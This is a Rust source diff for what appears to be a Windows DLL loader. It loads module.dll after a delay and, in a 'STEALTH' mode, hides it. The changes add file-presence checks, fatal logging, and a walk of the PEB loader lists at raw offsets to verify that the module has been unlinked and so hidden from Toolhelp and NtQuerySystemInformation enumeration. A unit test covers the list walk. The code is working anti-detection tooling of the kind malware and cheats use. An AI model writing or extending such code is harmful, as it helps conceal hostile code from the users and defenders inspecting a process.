@@ -175,25 +175,83 @@ fn hide_module(module: win::HMODULE) {
     }
 }
 
+fn module_file_present(path: &[u16]) -> Result<(), u32> {
+    unsafe {
+        let handle = win::CreateFileW(
+            path.as_ptr(),
+            win::GENERIC_READ,
+            win::FILE_SHARE_READ | win::FILE_SHARE_WRITE,
+            ptr::null_mut(),
+            win::OPEN_EXISTING,
+            win::FILE_ATTRIBUTE_NORMAL,
+            ptr::null_mut(),
+        );
+        if handle == win::INVALID_HANDLE_VALUE || handle.is_null() {
+            return Err(win::GetLastError());
+        }
+        win::CloseHandle(handle);
+    }
+    Ok(())
+}
+
+unsafe fn list_has_base(head: *mut ListEntry, base: usize) -> bool {
+    unsafe {
+        let mut cur = (*head).flink;
+        while !cur.is_null() && cur != head {
+            if *(cur.cast::<u8>().add(0x30) as *const usize) == base {
+                return true;
+            }
+            cur = (*cur).flink;
+        }
+    }
+    false
+}
+
+// Toolhelp reads the same PEB loader lists; NtQuerySystemInformation filtering
+// hangs off the extent recorded by hide_module.
+fn peb_has_module(base: usize) -> bool {
+    let peb = peb();
+    if peb.is_null() {
+        return false;
+    }
+    unsafe {
+        let ldr = *(peb.add(0x18) as *const *mut u8);
+        if ldr.is_null() {
+            return false;
+        }
+        list_has_base(ldr.add(0x10) as *mut ListEntry, base)
+    }
+}
+
 extern "system" fn lod(_param: *mut c_void) -> u32 {
     let full = util::path(state::dir(), config::MODULE_DLL);
     if full.is_empty() || full.len() >= MAX_PATH {
-        trace("lod: no path");
+        detlog::fatal("LODR FAIL no module.dll path");
+        return 0;
+    }
+    if let Err(err) = module_file_present(&full) {
+        detlog::fatal(&format!("LODR FAIL module.dll missing err={err}"));
         return 0;
     }
     unsafe { win::Sleep(5000) };
     let module = unsafe { win::LoadLibraryW(full.as_ptr()) };
     if module.is_null() {
-        trace(&format!(
-            "lod: LoadLibraryW failed err={}",
-            unsafe { win::GetLastError() }
-        ));
+        let err = unsafe { win::GetLastError() };
+        detlog::fatal(&format!("LODR FAIL LoadLibraryW err={err}"));
         return 0;
     }
     trace(&format!("lod: module={:p}", module));
     if config::STEALTH {
         hide_module(module);
         let (base, size) = state::hidden_module();
+        let in_peb = peb_has_module(module as usize);
+        if base != module as usize || size == 0 || in_peb {
+            detlog::fatal(&format!(
+                "LODR FAIL hide module={:p} base={base:#X} size={size:#X} peb={}",
+                module, in_peb as u8
+            ));
+            return 0;
+        }
         trace(&format!("lod: hidden base={base:#X} size={size:#X}"));
     }
     0
@@ -739,6 +797,32 @@ mod tests {
     fn ep_a_rejects_a_null_target() {
         unsafe {
             assert!(!ep_a(ptr::null()));
+        }
+    }
+
+    #[test]
+    fn list_has_base_finds_only_the_linked_module() {
+        unsafe {
+            let head = win::VirtualAlloc(
+                ptr::null_mut(),
+                0x40,
+                win::MEM_COMMIT | win::MEM_RESERVE,
+                win::PAGE_READWRITE,
+            ) as *mut ListEntry;
+            let entry = win::VirtualAlloc(
+                ptr::null_mut(),
+                0x40,
+                win::MEM_COMMIT | win::MEM_RESERVE,
+                win::PAGE_READWRITE,
+            ) as *mut u8;
+            assert!(!head.is_null() && !entry.is_null());
+            (*head).flink = entry as *mut ListEntry;
+            (*head).blink = entry as *mut ListEntry;
+            (*entry.cast::<ListEntry>()).flink = head;
+            (*entry.cast::<ListEntry>()).blink = head;
+            ptr::write_unaligned(entry.add(0x30) as *mut usize, 0x1234);
+            assert!(list_has_base(head, 0x1234));
+            assert!(!list_has_base(head, 0x5678));
         }
     }
 
